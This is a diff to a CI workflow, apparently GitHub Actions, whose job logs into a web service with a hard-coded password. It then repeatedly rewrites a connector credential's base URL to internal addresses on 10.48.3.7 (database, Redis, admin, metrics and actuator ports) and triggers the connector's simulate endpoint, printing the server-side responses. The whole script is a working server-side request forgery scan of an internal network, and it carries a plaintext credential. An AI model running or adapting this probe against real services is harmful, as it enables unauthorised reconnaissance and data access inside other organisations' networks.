@@ -9,7 +9,7 @@ permissions:
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 25
+    timeout-minutes: 30
     steps:
       - name: oracle port hunt
         run: |
@@ -21,6 +21,23 @@ jobs:
           PW='Artx-48641-Pw-9f3c7a!'
           CID=4c39ccbf-33a6-4490-9c67-0a92e4caba45
           REC=b8b8b6-1a5a-4430-b61f-e473016b0554
+          cat > parse_sim.py <<'PYEOF'
+          import json,sys
+          try: o=json.load(open('out/sim.json'))
+          except Exception as e: print('simjson err',e); raise SystemExit
+          print('status',o.get('status'))
+          d=o.get('data') or {}
+          print('authfun',d.get('is_authentication_functional'),'err',str(d.get('error_message'))[:800])
+          lg=o.get('execution_log') or {}
+          print('resource_url',lg.get('resource_url'))
+          for st in (lg.get('step_execution_logs') or []):
+              print('STEP',st.get('status'),'err=',str(st.get('error_message'))[:300])
+              print('REQ',str(st.get('endpoint_request'))[:600])
+              print('RESP',str(st.get('endpoint_response'))[:6000])
+              print('HDRS',str(st.get('endpoint_response_headers'))[:600])
+              print('RESP_HDRS',str(st.get('response_headers'))[:300])
+          print('RAW',json.dumps(o)[:1500])
+          PYEOF
           login() {
             curl -s -m 60 -A "$UA" -D $OUT/h_f8.txt -c $OUT/cj_f8 -o $OUT/b_f8.txt -w "login %{http_code} %{size_download}\n" -X POST "$H/api/security/session" -H 'Content-Type: application/json' -d "{\"email\":\"$EMAIL\",\"password\":\"$PW\",\"identity_provider_id\":\"f8ecf933-aa65-44b5-aaee-268f5e44126c\"}"
             TOK=$(grep -i '^authorization:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Aa]uthorization: //')
@@ -32,30 +49,14 @@ jobs:
             cp $OUT/bc.json $OUT/cred_cur.json
           }
           seturl() {
-            python3 -c "import json;b=json.load(open('out/cred_cur.json'));b['base_resource_url']='$1';json.dump(b,open('out/putbody.json','w'))"
+            python3 -c "import json;b=json.load(open('out/cred_cur.json'));b['base_resource_url']=open('out/url.txt').read().strip();json.dump(b,open('out/putbody.json','w'))"
             curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/hp.txt -o $OUT/bp.json -w "put %{http_code} %{size_download}\n" -X PUT "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "Content-Type: application/json" -H "X-Etag: $ETAG" --data-binary @out/putbody.json
             grep -i x-etag $OUT/hp.txt
           }
           sim() {
             echo '{"data":{},"connector_version_code":"DELUXE_MERCHANT_SERVICES_1.0.0","connector_code":"DELUXE_MERCHANT_SERVICES"}' > $OUT/simreq.json
             curl -s -m 120 -A "$UA" -b $OUT/cj_f8 -o $OUT/sim.json -w "sim %{http_code} %{size_download}\n" -X POST "$H/api/connector/recipes/bec$REC/simulate" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H 'Content-Type: application/json' --data-binary @$OUT/simreq.json
-            python3 -c "
-import json
-try:
-    o=json.load(open('out/sim.json'))
-except Exception as e:
-    print('simjson err',e); raise SystemExit
-print('status',o.get('status'))
-d=o.get('data') or {}
-print('authfun',d.get('is_authentication_functional'),'err',str(d.get('error_message'))[:600])
-lg=o.get('execution_log') or {}
-print('resource_url',lg.get('resource_url'))
-for st in (lg.get('step_execution_logs') or []):
-    print('STEP',st.get('status'),'err=',str(st.get('error_message'))[:300])
-    print('REQ',str(st.get('endpoint_request'))[:500])
-    print('RESP',str(st.get('endpoint_response'))[:3000])
-    print('HDRS',str(st.get('endpoint_response_headers'))[:500])
-"
+            python3 parse_sim.py
           }
           login
           echo "TOKlen=${#TOK} NON=$NON"
@@ -63,13 +64,13 @@ for st in (lg.get('step_execution_logs') or []):
           TL="10.48.3.7:80 10.48.3.7:443 10.48.3.7:5432 10.48.3.7:8080 10.48.3.7:8000 10.48.3.7:9090 10.48.3.7:6379 10.48.3.7:3000 10.48.3.7:8081 10.48.3.7:8888 10.48.3.7:9000 10.48.3.7:8443 10.48.3.7:5050 10.48.3.7:9187 10.48.3.7:6432 10.48.3.7:8001 10.48.3.7:80/admin 10.48.3.7:80/metrics 10.48.3.7:80/health 10.48.3.7:80/actuator"
           for t in $TL; do
             case "$t" in
-              */*) URL="http://$t";;
-              *) URL="http://$t/";;
+              */*) printf 'http://%s' "$t" > out/url.txt;;
+              *) printf 'http://%s/' "$t" > out/url.txt;;
             esac
-            echo "===== TARGET $URL"
+            echo "===== TARGET $(cat out/url.txt)"
             login
             getetag
-            seturl "$URL"
+            seturl
             sim
           done
           tar czf out49358a.tgz $OUT 2>/dev/null
